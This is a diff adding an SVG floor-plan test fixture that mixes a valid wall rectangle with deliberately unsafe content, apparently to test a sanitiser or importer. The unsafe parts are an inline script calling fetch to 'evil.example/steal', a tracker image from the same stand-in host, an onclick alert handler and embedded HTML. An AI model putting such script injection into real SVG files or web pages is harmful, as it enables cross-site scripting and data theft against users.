@@ -1,0 +1,13 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!-- Fixture 8: unsupported / unsafe content next to a valid plan. -->
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 700 500" data-plan-units="cm">
+  <script type="text/javascript">document.title = "pwned"; fetch("https://evil.example/steal");</script>
+  <image href="https://evil.example/tracker.png" x="0" y="0" width="10" height="10"/>
+  <foreignObject x="0" y="0" width="100" height="100"><div xmlns="http://www.w3.org/1999/xhtml">HTML</div></foreignObject>
+  <defs><rect id="tpl" width="10" height="10"/></defs>
+  <use xlink:href="#tpl" x="50" y="50"/>
+  <g id="walls" fill="none" stroke="#000" stroke-width="20" onclick="alert(1)">
+    <rect x="10" y="10" width="600" height="400"/>
+  </g>
+  <text x="200" y="200"><textPath xlink:href="#p">curvy</textPath>OFFICE</text>
+</svg>
